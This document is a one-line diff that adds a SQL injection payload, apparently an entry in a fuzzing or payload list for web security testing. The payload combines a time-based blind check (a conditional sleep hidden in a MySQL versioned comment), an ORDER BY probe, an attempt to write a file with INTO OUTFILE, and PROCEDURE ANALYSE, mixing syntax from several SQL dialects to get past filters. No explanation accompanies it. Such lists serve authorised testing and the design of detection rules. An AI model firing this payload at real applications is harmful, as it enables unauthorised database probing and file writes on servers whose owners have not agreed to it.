@@ -1,0 +1,1 @@
+1 and (case when 2>1 then /*!50000sleep*/(5) else db..t end) order by 1,[x] into outfile 0x41 procedure analyse()
